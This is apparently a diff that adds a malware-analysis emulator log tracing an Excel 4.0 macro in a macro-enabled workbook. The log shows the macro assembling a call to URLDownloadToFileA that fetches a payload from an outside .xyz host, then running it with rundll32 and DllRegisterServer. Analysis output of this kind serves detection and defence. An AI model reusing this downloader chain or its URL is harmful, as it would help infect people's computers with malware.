@@ -1,0 +1,24 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc3!AU11
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc3!AU11
+XLM:AU13                                         , FullEvaluation    , FORMULA("URLMon",Doc3!AQ13)
+XLM:AU13                                         , FullEvaluation    , false
+XLM:AU14                                         , FullEvaluation    , FORMULA("URLDownloadToFileA",Doc3!AQ14)
+XLM:AU14                                         , FullEvaluation    , false
+XLM:AU15                                         , FullEvaluation    , FORMULA("JJCCBB",Doc3!AQ15)
+XLM:AU15                                         , FullEvaluation    , false
+XLM:AU16                                         , FullEvaluation    , FORMULA("http://qvqy23thdsed03xjeqtf.xyz/gf.gif",Doc3!AQ16)
+XLM:AU16                                         , FullEvaluation    , false
+XLM:AU17                                         , FullEvaluation    , FORMULA("rundll3",Doc3!AQ18)
+XLM:AU17                                         , FullEvaluation    , false
+XLM:AU18                                         , FullEvaluation    , FORMULA(",DllRegisterServer",Doc3!AQ19)
+XLM:AU18                                         , FullEvaluation    , false
+XLM:AU22                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://qvqy23thdsed03xjeqtf.xyz/gf.gif","..\iuhdvcl.ckd",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://qvqy23thdsed03xjeqtf.xyz/gf.gif","..\iuhdvcl.ckd",0,0) -> 0 [PartialEvaluation]
+XLM:AU22                                         , FullEvaluation    , AW6()
+XLM:AW6                                          , FullEvaluation    , Doc1!AJ5()
+XLM:AW6                                          , FullEvaluation    , true
+XLM:AJ5                                          , HostAction        , EXEC("rundll32 ..\iuhdvcl.ckd,DllRegisterServer")
+XLM:AJ5                                          , FullEvaluation    , Doc2!A100()
+XLM:AJ5                                          , FullEvaluation    , true
+XLM:A100                                         , End               , HALT()
